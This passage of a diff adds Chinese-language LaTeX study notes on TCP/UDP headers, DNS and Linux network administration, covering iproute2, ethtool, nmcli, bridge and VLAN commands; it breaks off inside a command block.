+      \end{itemize}
+    \item window size\\
+      是收方告訴送方願意接收的大小
+    \item data offset\\
+      TCP header 大小，單位是 4bytes，最小是 5 最大是 15 包含 option 欄位
+      ，因此這也是 TCP data 開始的 offset。
+    \item 控制 bits\\
+      \begin{itemize}
+        \item CWR Congestion window reduced (CWR) 如果是 1，送方告訴收方
+          收到 network congestion 指示
+        \item ECE ECN-Echo 
+          \begin{itemize}
+            \item SYN 1, 兩邊是 ECN enabled
+            \item SYN 0, CWR 與 ECE 都是1，告訴 TCP 送方有網路 congestion
+          \end{itemize}
+        \item URG urgent point 值有意義。
+        \item ACK ACK
+        \item PSH 要求 push buffer 到收方。
+        \item RST reset connection
+        \item SYN SYN
+        \item FIN FIN
+      \end{itemize}
+    \item urgent point 16 bits\\
+      如果 URG bit 是 1，則表示從 seq number 的 offset 是最後 urgent data
+      byte。
+  \end{itemize}
+  TCP port
+  \begin{itemize}
+    \item Well known Ports, 0 \~{} 1023 這是 IANA 指定的服務，必須是 root 使
+      用為系統服務的 port。
+    \item Registered Ports, 1024 \~{} 49151 一般 end user 可以使用 port 做為
+      service port。
+    \item Ephemeral Ports, 49152 \~{} 65535 一般 user client 用來連結的 port。
+  \end{itemize}
+
+  \subsubsection{IPv4 flow control}
+  TCP 使用可滑動的 window flow control，在每一個 TCP segment，收方設定一個 receive window
+  表示能在增加收進來的 byte，送方可以只送最多這個 window 指定的數目，直到等到下一個 ack
+  與更新的 window 大小。
+  \\\\
+  TCP 使用 4 個有名的演算法來做 congestion control: slow start, congestion avoidance,
+  fast retransmit 與 fast recovery，不過也忘光了，哈哈。
+  
+  \subsubsection{udp v4}
+  \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/udp-header.png}
+  \end{center}
+  重點有
+  \begin{itemize}
+    \item length 16 bits\\
+      包含 header 與 data 兩個的總長度，單位是 bytes，最短 8 bytes， 就是沒有
+      data 只有 header，因為下面是 IPv4 所以 data 最大也只能 65507。
+    \item checksum 16 bits\\
+      跟 TCP v4 一樣的 checksum，16 bits 的 1 補數計算，不過在 IPv4 的 UDP
+      checksum 不是必須，只是 optional 的。
+  \end{itemize}
+
+  \subsection{Domain Name Service}
+  太多 IP 實在難以記憶，\href{https://en.wikipedia.org/wiki/Domain_Name_System}
+  {DNS} 是個人類能記憶的英文名與 IP 地址對應的服務。Server 使用 UDP port 53。
+  其中有兩大類服務
+  \begin{itemize}
+    \item DNS resolver, public recursive name server\\
+      這是單純提供機器詢問 IP 與 domain name 的對應，就是手動可以放在
+      /etc/resovle.conf 的服務。
+      \begin{table}[H]
+        \center
+        \begin{tabular}{|ll|}
+          \hline
+          Google & 8.8.8.8 8.8.4.4\\
+          Cloudflare & 1.1.1.1 1.1.1.2 1.1.1.3\\
+          Quad9 & 9.9.9.9 9.9.9.10 9.9.9.11 \\
+          Oracle/DynDNS & 216.146.35.35 216.146.35.36 \\
+          Cisco/OpenDNS & 208.67.222.220 208.67.222.222\\
+          \hline
+        \end{tabular}
+        \caption{世界常用的公開 DNS server}
+      \end{table}
+
+    \item DNS provider, managed DNS provider\\
+      這是有提供 domain name 付費申請放入 DNS 資料庫的服務，這在一般做機器
+      cloud hosting 的公司，像 Amazon, Google, Microsoft ... 也都有這項服務
+      \begin{table}[H]
+        \center
+        \begin{tabular}{|ll|}
+          \hline
+            Cloudflare & https://www.cloudflare.com \\
+            ClouDNS & https://www.cloudns.net/\\
+            Oracle/DynDNS & https://www.dyndns.com \\
+            DigitalOcean & https://digitalocean.com \\
+            No-IP & https://www.noip.com \\
+          \hline
+        \end{tabular}
+        \caption{付費 DNS 資料庫申請服務}
+      \end{table}
+  \end{itemize}
+  整個 DNS 架構一樣也是用 tree 來一層層推下去，每個 tree node 有 Resource
+  Record (RR)，這個 RR 紀錄著關於一個 domain 名的相關資訊
+  \begin{itemize}
+    \item A record
+    \item AAAA record
+    \item MX record
+    \item TXT
+  \end{itemize}
+  整個 database 是由不同的區域 zone 所組成，每個小孩分支就是一個 subzone，每個
+  上層 zone 有其 authority，然後可以委任 delegate 下面 subzone 的 DNS server
+  來管理其某個 subdomain，例如 c.b.a 可以委任 d.c.b.a 管理所有 x.d.c.b.a
+  的詢問。
+  \\\\
+  應用
+  \begin{itemize}
+    \item resolvers
+    \item WHOIS 
+    \item record proxy/cache 快取
+    \item reverse lookup 反解
+    \item DDNS (dynamic DNS) 是因為後來 IP 不夠用，所以大部分從 ISP 得到的
+      都不是固定 IP ，而是會隨時改變的 IP，如果有註冊某個 domain name 綁某
+      個 IP，然後 IP 變了 要能隨時去改變 DNS record 的能力為 DDNS。
+  \end{itemize}
+
+  \subsection{取得 IP 方法}
+    在 layer 3 上的轉運站，mac address 必須黏上一個 IP 位址，這樣的 IP 位址
+    取得可以
+    \begin{itemize}
+      \item static\\
+        自己隨便定死一個，如果是 public 的要按照 IP 的拓樸規定。
+      \item PPP 的 IPCP (IP control protocol)\\
+        在 PPP 中，login 成功接下來有 IPCP 來溝通 IP 位址，這在點對點應用上
+        很常用。
+      \item dhcp (dynamic host configuration protocol)\\
+        在 ethernet 這樣的 star LAN 上，動態發給連上網路的機器 IP 的方法。
+        DHCP client 發出 broadcast DHCPDISCOVER，LAN 上的 DHCP server 就會
+        回應 DHCPRESPONSE
+    \end{itemize}
+
+\section{Linux data link 工具}
+對 Unix/Linux 系統來說，傳輸通訊I/O 都只是一個檔案操作，對檔案的 read/write
+就是 I/O 的 in/out，所以很多會跟命令的 pipe 觀念， process 的 stdin/stdout 
+一樣，所以很多一般檔案工具程式也能對網路做觀察，測量，只是網路工具寫作時，
+不是像一般檔案呼叫 open() 得到 file descriptor， 而是用 socket() 得到，呼叫
+時的參數有分
+\begin{itemize}
+  \item BSD socket - 可以跨機器不同 process 的溝通 IPC，傳進去的參數跟位址參
+    照有 IP 與 TCP port。
+  \item UNIX domain socket - 只能在同機器上不同 process 的 IPC，傳進去的參數
+    與位址通常是一個 socket 型態的檔案路徑， 有很多對本機檢測的工具用 unix
+    domain socket 檔來溝通的。
+\end{itemize}
+在安裝時，已經碰到的常用工具有
+\begin{itemize}
+  \item iproute2 工具包，包括 ip, ss, tc, bridge, lnstat 等程式，這是取代
+    傳統的 net-tools 工具包的。
+  \item iwd/\verb=wpa_supplicant= 用來設定無線網路工具包。
+  \item NetworkManager redhat 系列使用設定網路工具包。
+  \item systemd-networkd systemd 提供的網路設定與 dhcp client 工具。
+  \item dhclient 單純 dhcp client，不過原作者 ISC 組織已經宣佈不再維護了，這
+    後續會改用 dhcpcd。
+\end{itemize}
+目前常用其他工具包有
+\begin{itemize}
+  \item ethtool Linux 特有的工具，可以對於 data link 這一層做更細微的設定，
+    主要是 kernel 內部有個特殊 ethtool interface 把有關 ethernet 網卡的特殊
+    功能設定統整做出 API 讓上面運用。
+  \item iptables/nftables 做 packet filtering, forwarding, firewall rule。
+  \item tcpdump 能看 packet 的屬性並抓出特別要的。
+  \item nmap/ncat/socat 建立雙向網路 IPC 通道工具包。
+  \item netperf, iperf 網路測量工具。
+\end{itemize}
+
+  \subsection{kernel 基本設定}
+  kernel 內的一些重要網路模組有
+  \begin{itemize}
+    \item device driver netdev，最基本網路晶片的 interface 與功能，kernel 以
+      上軟體部份是不需要管 ethernet preamble，jam 等電路的 bits，但是有整個
+      src mac 到 FCS 整段 ethernet frame 的資料的，這也是每個 kernel interface
+      所看得到的。
+    \item tcp/ip stack 就是實做那些 TCP/IP 等 protocol 解讀的。
+    \item netfilter 對 packet 做 forwarding, nat, firewall 等功能，這是
+      netfilter.org 組織一直維護的模組，過去架構有 ipchains, iptables 到最
+      新的 nftables，ipchains 已經從 kernel 拿掉了，iptables 還要一段時間。
+      \\\\
+      netfilter 裡面有個很重要的模組 connection track (conntrack, ct) 是紀錄
+      與維護 connection 的狀態。這裡的 connection 是所有可能的 flow ，不光是
+      TCP/UDP connection。
+    \item bpf (berkeley packet filter) 另一個 filter 模組，原本是捕捉 packet
+      ，後來提供更有效率與 API 給使用者做網路 event 的補抓與回應， bpf 一樣有
+      connection track, ct，自己的模組， user space 的程式可以傳一個 byte code
+      的 bpf 程式進去 kernel 由 kernel 執行， 有 cBPF (classical bpf) 與後來
+      更改良 eBPF (extend bpf) 可用。
+    \item XDP (express datapath) kernel 中對於 packet 在這些模組的流向稱為
+      datapath，對於這些 flow 的資料與操作， 有的人有一些增進效能的想法就會
+      實做看看，目前還有 \verb=AFD_XDP= 等等。
+  \end{itemize}
+  系統中的網路傳輸，有很多看不見的連線，不管是 ntp, dns, http, arp ... ，所以
+  packet 長度都亂七八糟時刻變化，從應用層到 tcp frame, ip frame, ethernet
+  frame， 每次包括 ethernet 往上傳的合成 aggregation 或 ip 往下傳的切割
+  fragmentation，kernel 在 tcp/ip 那邊的解讀模組，與 driver ethernet 這邊的模
+  組，都會有 queue buffer 來處理這些不同層的分段 network segment packet，傳統上
+  \begin{itemize}
+    \item 有幾種 size 要注意
+      \begin{itemize}
+        \item 有多少個 queue，現代多核 CPU，可以平行處理，所以 queue 可以有很
+          多個。
+        \item 整個 queue 有 queue 的長度，queue 長度大，就不會很快滿了，但就
+          需要多的記憶體，可多處理，queue 太小就會造成處理瓶頸。
+        \item 單一 buffer 有 buffer 大小(就是宣告的 struct 代表一個 packet
+          的資料，資料結構也有大小，當很多 packet 時，記憶體也吃很多的，
+        \item struct buffer 裡面有指標 pointer 指向真正 packet 內容的記憶體
+          位址，根據 protocol 有最大 size，ip 就是 64k，ethernet 就是 1.5k。
+      \end{itemize}
+    \item IP layer buffer 在 kernel 為 socket kernel buffer
+      (skb struct \verb=sk_buff=) ，skb 裡面會再有 pointer 指向真正 packet
+      內容，packet 最大是 64k。
+    \item ethernet driver queue 同理 driver 那邊也有 所謂 ring buffer 一般
+      處理 stream，都用固定長度的
+      \href{https://en.wikipedia.org/wiki/Circular_buffer}{circular queue}，
+      ring linked list，driver queue 內定是 (ip link 看到的 qlen 1000)
+      ， ethernet 最大 packet 是 1.5k，所以最大 IP 切成最大 ethernet segment
+      為 43 左右。
+  \end{itemize}
+  \begin{center}
+    \includegraphics[width=0.6\textwidth]{images/net-queue-buf.png}
+  \end{center}
+  每次封裝切割，都會耗掉 CPU 能量去做這些事，但現在有的網路晶片等於是小電腦
+  microp ，能提供 offload 做封裝切割， kernel 可以把一大筆的 packet 一狗票的
+  buffer 丟給 NIC 處理，不用自己切割 segmentation ，CPU 把 loading offload 到
+  NIC 去，這會減少 CPU 的負擔， 但必須要 driver 特別去呼叫，於是 Linux kernel
+  提供了一些工具，讓 driver 可以實做
+  \begin{itemize}
+    \item tso (TCP segmentation offload) 讓網路卡硬體切割 TCP frame 往下。
+    \item lro (receive offload) 讓網路卡硬體往上收集成大 TCP frame。
+    \item uso (UDP segmentation offload) 大 UDP frame 切成 TCP frame，這
+      已經不再支援。
+    \item gso (generic segmentation offload) 在沒有硬體支援下，由 kernel 讓
+      CPU 來做切割動作
+    \item gro (generic receive offload) 在沒有硬體支援下，還是由 kernel 讓
+      CPU 做收集的動作。
+  \end{itemize}
+  以 tso 打開來說，kernel 要往下切割時，會先看這個網卡有沒有這功能，如果有
+  那麼丟給 ethernet drvier 的 buffer queue 時就不理他，如果沒有而 gso 有打
+  開時，那麼 kernel 就會用 software 的方式切割後再丟。
+  \begin{center}
+    \includegraphics[width=0.6\textwidth]{images/gso-gro.png}
+  \end{center}
+  除了 offload 外，現在因為 CPU 都是 multi-core 的，傳統上 CPU 接到 interrupt
+  處理，跳到 driver 裏面， driver 去把硬體上的資料讀出，放到 ring buffer
+  (driver queue) ，然後組裝 frame 後往上層(socket buffer) 報。 現在有的高級
+  ethernet chip，是有所謂的 RSS (Receive Side Scaling) ， multi-queue 或叫
+  channels 的功能， driver 能夠設定多個 IRQ channel  ，並且通常每個是對應到
+  一個CPU core，則多個 CPU 變成 interrupt 多工，每個有專屬的 ring buffer
+  (driver queue)，然後由於要避免單一 connection 的 packet 被不同 queue 處理
+  後的前後 packet 順序重組，所以 packet 處理的 queue 不是 round robin 的，
+  而是用一個 hash algorithm 來決定。
+  \\\\
+  傳統上 ring buffer 數目只有一個，Linux 提供兩種方法，一種就是 power-of-2
+  ，就是 2, 4, 8 ...等，好處是用 CPU 的指令 bitwise-AND 會比用 module (除法)
+  快，用這計算 buffer 中剩下的空間大小會比較快，所以現在 linux 中高級 driver
+  的 ring buffer 有可能有 2, 4, 8 個數目的 ring buffer。
+
+  \subsubsection{interface naming}
+  Linux kernel 早期對 interface 命名是 eth0, eth1 ...，這樣的命名是看不出網卡
+  是插在哪一個 slot 上，這對維護人員造成困擾，application 要特定的設定某些
+  traffic 或者特定硬體使用時，因為eth0, eth1...這樣的名字沒有相對硬體資訊在
+  裏面，會不好用，所以有 
+  \href{https://en.wikipedia.org/wiki/Consistent_Network_Device_Naming}
+  {Consistent Network Device Naming} 命名法，這其實很早 Solaris 上就是類似這
+  樣的命名方法，systemd/udev 在 197 版後使用
+  \href{https://www.freedesktop.org/software/systemd/man/latest/systemd.net-naming-scheme.html}
+  {Predictable Network Interface Names} 命名法，kernel 內原始程式還是用 eth0
+  這種命名，主要是 udev rule 在創造網路 interface 時，改了名字。用 udevadm
+  info 或 udevadm test-builtin \verb=net_id= 命令
+  \begin{verbatim}
+$ udevadm info /sys/class/net/eno1/
+P: /devices/pci0000:00/0000:00:19.0/net/eno1
+M: eno1
+R: 1
+J: n2
+U: net
+I: 2
+E: DEVPATH=/devices/pci0000:00/0000:00:19.0/net/eno1
+E: SUBSYSTEM=net
+E: INTERFACE=eno1
+E: IFINDEX=2
+E: USEC_INITIALIZED=809370
+E: ID_NET_DRIVER=e1000e
+E: ID_NET_NAMING_SCHEME=v257
+E: ID_NET_NAME_MAC=enx989096b8ea40
+E: ID_OUI_FROM_DATABASE=Dell Inc.
+E: ID_NET_LABEL_ONBOARD= Onboard LAN
+E: ID_NET_NAME_ONBOARD=eno1
+E: ID_NET_NAME_PATH=enp0s25
+E: ID_BUS=pci
+E: ID_VENDOR_ID=0x8086
+E: ID_MODEL_ID=0x153a
+E: ID_PCI_CLASS_FROM_DATABASE=Network controller
+E: ID_PCI_SUBCLASS_FROM_DATABASE=Ethernet controller
+E: ID_VENDOR_FROM_DATABASE=Intel Corporation
+E: ID_MODEL_FROM_DATABASE=Ethernet Connection I217-LM
+E: ID_PATH=pci-0000:00:19.0
+E: ID_PATH_TAG=pci-0000_00_19_0
+E: ID_NET_LINK_FILE=/usr/lib/systemd/network/99-default.link
+E: ID_NET_NAME=eno1
+E: SYSTEMD_ALIAS=/sys/subsystem/net/devices/eno1
+E: TAGS=:systemd:
+E: CURRENT_TAGS=:systemd:
+  \end{verbatim}
+  en 表示 ethernet，o 表示 onboard，如果是 enp0s25f3 表示 pci slot function。
+  kernel command line 可以設 net.ifnames=0 與 biosdevname=0 ，這樣就不會改名。
+  \\\\
+  很多基本資訊還是可以從 /sys 下得到，例如硬體有沒有 up，有沒有 ethernet link
+  pulse
+  \begin{verbatim}
+$ cat /sys/class/net/eno1/carrier
+$ cat /sys/class/net/eno1/address
+  \end{verbatim}
+
+  \subsubsection{basic ip command}
+  原本 UNIX 設定網路的基本命令是
+  \begin{verbatim}
+# ifconfig
+# route
+....
+  \end{verbatim}
+  以前的工具包是 net-tools，包含了 ifconfig, route, netstat, mii-tool, arp，
+  Linux 後來有了 iproute2 套件，現在多用 iproute2 工具包命令， 連工具軟體跟
+  其他類 UNIX 越來越不一樣。
+  \begin{center}
+  \begin{tabular}{|c|c|c|}
+    \hline
+    傳統古早 UNIX/Linux, net-tools & iproute2 & 作用 \\
+    \hline
+    ifconfig & ip addr, ip link & 設定 ip 與 interface\\
+    \hline
+    route & ip route & 設定 Routing tables \\
+    \hline
+    arp	& ip neigh & 設定 Neighbors \\
+    \hline
+    iptunnel & ip tunnel & Tunnels \\
+    \hline
+    nameif, ifrename & ip link set name & 重新命名網路界面\\
+    \hline
+    ipmaddr & ip maddr	& Multicast \\
+    \hline
+    netstat & ss, ip route & 網路狀態統計 \\
+    \hline
+    brctl & bridge & bridge 設定 \\
+    \hline
+  \end{tabular}
+  \end{center}
+  基本使用設定 link up/down, 黏上 IP，設定 default route，看 arp table
+  \begin{verbatim}
+# ip link show              <=>  # ifconfig -a
+# ip link set dev enp1s0 up <=>  # ifconfig enp1s0 up
+
+# ip addr add 10.0.0.45/24 dev enp1s0
+# ifconfig enp1s0 10.0.0.45 netmask 255.255.255.0
+
+# ip route add default via 10.0.0.1 dev enp1s0
+# route add default gw 10.0.0.1 netmask 255.255.255.0
+
+# ip neigh
+# arp -a
+
+特別其他詳細資訊
+# ip route list table all
+# ip -d link show
+  \end{verbatim}
+  一個 mac 可以有多個 IP 黏在上面，kernel 內部創造出一個 interface，是要建立
+  記憶體的，通常 interface 會有類似 struct 的 C 結構，這不是很好，在
+  interface 的結構上，可以給一個 IP alias 別名。
+  \begin{verbatim}
+# ifconfig eno1:0 192.168.1.2
+# ifconfig eno1:1 192.168.1.3
+
+# ip addr add 192.168.1.2/24 dev eno1
+# ip addr add 192.168.1.3/24 dev eno1
+# ip addr show
+  \end{verbatim}
+  除了原本的 link, addr, route, neigh 基本設定外，ip link 中可以設定一些
+  layer 2 的參數，
+  \begin{itemize}
+    \item arp 設定要不要回應 arp request。
+    \item carrier ethernet linking pulse，跟 up/down 一樣，通常 port 燈
+      的顏色會不一樣，ethernet port 的 up/down 是有邏輯認知上與真的 power
+      up/down 的，關掉 carrier 等於真的關掉硬體上的 up/down。
+    \item mtu 設定最大 mtu，9000 就是 Jumbo packet，設在 Jumbo 要小心兩邊
+      switch 網卡晶片都要有支援，不然 IP header DF bit 沒設會一直重傳更慘。
+    \item promisc 設定 ethernet 晶片在 promisc mode。
+    \item txqueuelen,txqlen 這是 kernel 內部 driver ring buffer queue 長度，
+      接收網卡上 packet buffer 有多少個，不是 ip layer 那邊的， 內定值是 1000。
+      太多浪費記憶體，太少網路塞車，10G 以上網路可以設 2500 到 10000。 
+      \begin{verbatim}
+# ip link 
+# cat /sys/class/net/eno1/tx_queue_len
+      \end{verbatim}
+    \item gso/gro 是 gso (generic segmentation offload) 與 gro (generic
+      receive offload)，
+      \begin{itemize}
+        \item \verb=gso_max_size= 單位是 bytes ，進 driver queue 的所有上層最大
+          frame size，通常就是 65535，如果是 tso 的話，就是會整個 65535 都交給
+          網路晶片去切割成 ethernet 的 1500。
+        \item \verb=gso_ipv4_max_size= 單位是 bytes，是 ipv4 layer 的最大 frame
+          size 傳統上就是 65536，這只有設定 ipv4 最大，因為 layer 3 真確講起來
+          不只 ipv4，所以 \verb=gso_max_size= 用於所有 layer 3。
+        \item \verb=gro_max_size= 單位是 bytes，這是接收時。
+        \item \verb=gro_ipv4_max_size= 單位是 bytes 接收時，ipv4 的 packet。
+        \item \verb=gso_max_segs= 單位是 PACKETS，這是當 layer 3 切下來時，
+          最多只能切這麼多個 segments。
+      \end{itemize}
+    \item netns 給一個 Linux network namespaces，以用來區隔不同 process 使
+      用。這通常是跟 cgroup container 一起用的情況，可以在不同 network
+      namespace 執行一個 process，會看到不同的網路 interface 名。
+      \begin{verbatim}
+# ip netns add blue
+# ip link set enp1s0 netns blue
+# ip netns exec blue ip tuntap add tap0 mode tap
+# ip netns exec blue ip link
+      \end{verbatim}
+  \end{itemize}
+  %Byte Queue Limits (BQL)
+  %Queueing Disciplines (QDisc)
+
+  \subsubsection{ethtool}
+  \begin{verbatim}
+ethtool -i driver
+ethtool -g show-ring
+ethtool -d register-dump
+ethtool -e eeprom-dump
+ethtool -k show-features show-offload
+ethtool -S statistics
+ethtool -l show-channels
+ethtool -c show-coalesce
+  \end{verbatim}
+  ethtool -k 看 kernel offload 細微設定，-K 設定想要參數
+  \begin{verbatim}
+# ethtool eth0
+# ethtool -k eth0 
+# ethtool -K eth0 tso on; ethtool -K gso on; ethtool -K gro on
+  \end{verbatim}
+\begin{itemize}
+  \item ethtool -x eth0\\
+    可以看出 ring buffer 數目。
+  \item ethtool -g eth0\\
+    可以看出 ring buffer 大小。
+  \item ethtool -l eth0\\
+    可以看出這張卡與 driver 有沒有 RSS 功能與 channel 數目的使用，通常為
+    CPU core數目。
+  \item ethtool -S eth0\\
+    卡的統計資料，包括tx, rx packet 數目等等。
+  \item ethtool -n eth0 rx-flow-hash udp4\\
+    用 -n 可以設定一些參數，這個例子在設定 RSS 的 hash algo，當發現是 ipv4
+    的 udp packet 時，以 source IP 跟 destination IP 為輸入得到哪個 queue 的
+    hash algo.
+\end{itemize}
+  receive 部份是在 sys.net.core.netdev\_max\_backlog。當寫程式時，用
+  setsockopt() 來設定時，
+  \begin{verbatim}
+setsockopt (socket_descriptor, SOL_SOCKET, SO_SNDBUF,
+    (char*)&sndsize, (int)sizeof(sndsize));
+setsockopt (socket_descriptor, SOL_SOCKET, SO_RCVBUF,
+    (char*)&rcvsize, (int)sizeof(rcvsize));
+  \end{verbatim}
+  read (RCV) / write (SND) 不可以超過系統的最大值 net.core.rmem\_max
+  net.core.wmem\_max
+  \begin{verbatim}
+[root@cyril-csp repository]# sysctl -a | grep rmem
+net.core.rmem_default = 212992
+net.core.rmem_max = 212992
+net.ipv4.tcp_rmem = 4096 87380 6291456
+net.ipv4.udp_rmem_min = 4096
+
+[root@cyril-csp repository]# sysctl -a | grep wmem
+net.core.wmem_default = 212992
+net.core.wmem_max = 212992
+net.ipv4.tcp_wmem = 4096 16384 4194304
+net.ipv4.udp_wmem_min = 4096
+  \end{verbatim}
+  如果程式中都沒呼叫setsockopt() 來設定 socket buffer 大小，那會根據
+  net.ipv4.tcp\_rmem net.ipv4.tcp\_wmem 的 3 個值，分別是 MIN DEFAULT MAX。
+  所以一開始會用 MIN 的大小。 可以用 iperf -w 用來設定 socket buffer 的大小。
+  \\\\
+  除了ethtool 外，最常用的就是 tcpdump , tcpdump -e -i eth0 -vvv 就可以讀出網
+  卡上提供的ethernet frame 資訊, 所以能讀出ethernet進出frame的長度與type為何。
+
+  \subsubsection{NetworkManager}
+  很多人抱怨 Linux 沒有統一，應該說人們對於其他作業環境也沒有很了解而已，所謂
+  統一只是個人熟悉的某個環境而已，世界上並沒有統一的環境界面，難道只習慣花台
+  幣就不能花美金？nmcli 是另一個做網路設定的工具，但加多了管理邏輯，簡單的設
+  定想法多了很多層，最基本的網路
+  \begin{itemize}
+    \item 要先確定 interface 是有加進來管理的，nmcli device 應該自動會看到
+      ethernet interface， 檢查 /etc/NetworkManager/NetworkManager.conf。
+    \item 要確定 device
+    \item 要建立修改 connection, nmcli connection edit new-connection
+    \item static 組態檔，在命令設定後，不用再傷腦筋，自動由 nmcli 建立在
+      \begin{verbatim}
+/etc/NetworkManager/system-connections/
+      \end{verbatim}
+  \end{itemize}
+  基本上會 iproute2 原本設定的，不一定要用它這套邏輯，redhat 家族的看來決定包
+  括 network bonding (nic teaming), 虛擬網路等所有網路都用這個來設定。
+  \\\\
+  命令比較基本就是 device 與 connection 兩個， connection edit 會進入一個 shell
+  ，主要建立一個 connection 是關於一個 interface
+  \begin{verbatim}
+# nmcli device
+# nmcli connection
+
+# nmcli device show enp1s0
+
+# nmcli device set enp1s0 managed yes autoconnect yes
+# nmcli device connect
+
+# nmcli connection edit enp1s0-connection
+# nmcli connection add type ethernet con-name "Enp1s0Connection" ifname enp1s0 \
+    ip4 192.168.1.100/24 gw4 192.168.1.1
+# nmcli connection up enp1s0-connection
+
+# nmcli connection show enp1s0-connection
+# nmcli connection down enp1s0-connection
+# nmcli device disconnect enp1s0
+  \end{verbatim}
+  wifi device type
+  \begin{verbatim}
+# nmcli device wifi list
+# nmcli device wifi rescan
+# nmcli device wifi connect SSID_or_BSSID password password ifname wlan1 profile_name
+  \end{verbatim}
+
+  \subsection{基本 topology}
+  ip link 命令裡面有很多 device type 是用來做 LAN topology 管理的
+
+    \subsubsection{dummy}
+    這是用來做測試 debug 的 interface，所有 data 送出會回到自己 interface，
+    類似 lo 但不一樣的是，當 kernel 建立一個 lo 的 ip 時，他的 route 會在
+    routing table type local 下，當用
+    \begin{verbatim}
+# ip route show proto kernel type local table all
+...
+local 127.0.0.0/8 dev lo table local scope host src 127.0.0.1
+local 127.0.0.1 dev lo table local scope host src 127.0.0.1
+....
+    \end{verbatim}
+    去看時，會發現 routing table 會有含整段網路的 route，127.0.0.0/8，在測試
+    時，其實這會浪費掉一個 CIDR。
+    \begin{verbatim}
+# ip link add dev dummy0 type dummy
+# ip addr add 192.168.1.100/24 dev dummy0
+# ip route show proto kernel type local table all
+...
+local 192.168.1.100 dev dummy table local scope host src 192.168.1.100
+...
+    \end{verbatim}
+    不會有 192.168.1.100/24 的整段網段的 routing table。
+
+    \subsubsection{bridge 與 bridge\_slave}
+    bridge 跟一般 port 的差別在於是有 forwarding 的 cache 的，port 有設定學習
+    mac address 以放進 forwarding table 的能力，也有 spanning tree protocol
+    (STP) 的機器，基本上 Linux kernel 軟體 bridge 能力，比 1990 年代的 bridge
+    還要強。
+    \begin{verbatim}
+# ip link add dev br0 type bridge
+# ip link set dev enp1s0 master br0
+# ip link show master br0
+# ip -d link show enps1s0
+# bridge -d link br0
+    \end{verbatim}
+    不用特別設定 type 是 bridge\_slave 選項，直接 set master 就可以了，
+    要脫離就是 ip link set enp1s0 nomaster， 檢查 forwarding data base
+    \begin{verbatim}
+# bridge fdb show
+    \end{verbatim}
+    Linux bridge/switch 重點
+    \begin{itemize}
+      \item 原本 OS 上的 interface eth0, eth1 ... 是能貼上 layer 3 IP 的
+        host interface，host interface 靠著線連上 bridge/swith port，所以
+        本來現實世界中，就有兩個 RJ45 洞洞。所以當我們說 interface 時，
+        盡量指的是 host 這邊的洞洞，port 指的是遠端 switch 的洞洞。
+      \item 當我們設定有一台虛擬 802.1d bridge switch，他能負責 broadcast
+        domain packet forwarding， 所以也通常是整個 LAN 下的 gateway，也能貼
+        上 IP，這個 br0 洞洞是 bridge/switch 那邊的一個管理 interface，不是
+        switch port，br0 也可變成 switch port 那就要多加 self 的修飾詞。
+      \item 一旦插上我們的 eth0, eth1 ... 或者假 tap0, tap1 ...， 這會變成
+        switch 上的 port，不能有 IP 黏在上面，就像不能設定家裡 switch port
+        IP, 因為不是 bridge 不能 forward packet。
+      \item 那 eth0 變成遠方洞洞，host 上的網路不就沒有了，所以 br0
+        就變成代表 host 上的 interface，自己 host 變成一台 bridge 了，只是
+        這台 bridge 機器上有 X，有 firefox ...，eth0 的 promicous 會被
+        enable ，所有 packet 都會從 eth0 進來，然後 br0 會處理，
+        ip -d link show eth0 會看出 eth0 port 很多參數被改動了。
+      \item vlan switch 則是多 port 802.1d switch，所以當 bridge 變成 vlan
+        switch 時，而且 port 變成是 trunk port 時，表示裡面有很多台 802.3
+        bridge，對應每個 VLAN， 每個 VLAN 可以貼上一個 IP 代表整個後面的
+        packet 轉發，這時每個 port 裡面要有假的 interface，如同 Cisco SVI，
+        這時我們會產生新的 Linux subinterface，eth1.1, eth0.100, br0.1,
+        br0.100 等代表不同 mac address 與不同 vlan layer 3 interface 來
+        黏上 IP。
+      \item 因此 eth0, eth1, tap0, tap1... 是 host interface，或是 802.1d
+        switch port 或是 VLAN access port 或者是 VLAN switch trunk port 是
+        要分清楚的。
+    \end{itemize}
+      
+    \subsubsection{VLAN}
+    一般 interface/port 上面可以設 VLAN，讓進出的 ethernet frame 都帶有 VLAN
+    tag，在一般 interface/port 上設
+    \begin{small}
+    \begin{verbatim}
+# ip link add vlan20 link eno1 type vlan id 20
+# ip -d link show vlan20
+8: vlan20@eno1: <BROADCAST,MULTICAST,M-DOWN> mtu 1500 qdisc noop state DOWN
+    mode DEFAULT group default qlen 1000
+    link/ether 12:b2:36:17:9c:5f brd ff:ff:ff:ff:ff:ff promiscuity 0
+    allmulti 0 minmtu 0 maxmtu 65535
+    vlan protocol 802.1Q id 20 <REORDER_HDR> addrgenmode eui64 numtxqueues 1 numrxqueues 1
+    gso_max_size 65536 gso_max_segs 65535 tso_max_size 65536 tso_max_segs 65535
+    gro_max_size 65536 gso_ipv4_max_size 65536 gro_ipv4_max_size 65536
+    \end{verbatim}
+    則如此設定一個 gateway (Cisco SVI) 變得簡單。
+    \begin{verbatim}
+# ip addr add 192.168.1.1/24 dev vlan20
+# ip -d addr show vlan20
+    \end{verbatim}
+    \end{small}
+    而要創造出一個能 forward 802.1q VLAN frame 的 switch/bridge 只要在 add
+    時多加 \verb=vlan_filtering 1= 就可以。用 bridge vlan 命令設定 swicth
+    port 為 turnk port，一旦 host interface 進入某 bridge 後，就變成 switch
+    那邊的 port，由 bridge vlan 設定 port，如果沒有設成 bridge port 則 bridge
+    vlan 命令無法設 vlan
+    \begin{verbatim}
+# ip link add br0 type bridge vlan_filtering 1
+改 bridge 變 vlan switch
+# ip link set br0 type bridge vlan_filtering 1
+# ip link set enp0s1 master br0
+
+access port
+# bridge vlan add vid 10 dev enp0s1
+
+trunk port
+# bridge vlan add vid 100-110 dev enp0s1
+
+give an ip to bridge
+# ip addr add 192.168.100.100/24 dev br0
+
+# bridge vlan show
+    \end{verbatim}
+    看看結果
+    \begin{verbatim}
+# ip -d link show master br0
+# ip -d link show br0
+# bridge -d vlan
+    \end{verbatim}
+    trunk port 可以用 \verb=100-110=，也可以用 100,101,102 逗號分開表示，
+    native vlan 設定是 pvid untagged，pvid 表示進入 port 時要加 vlan tag，
+    untagged 表示離開 port 時，所以兩個同時設，就表示 trunk port 的 native
+    vlan id。 使用 add 設定時，後來的設定會蓋掉前面的設定，如果 add 有 pvid
+    只會最後設的那個有 pvid， 內定 native vlan 有 1，也可以把他拔掉。
+    \\\\
+    如果 interface  是 Linux bridge type 則他不是 switch port ，是 bridge
+    interface ，要讓 bridge interface 也變同時代表 interface 與一個 bridge port
+    ，要多加 self 表示 switch port。
+    \begin{verbatim}
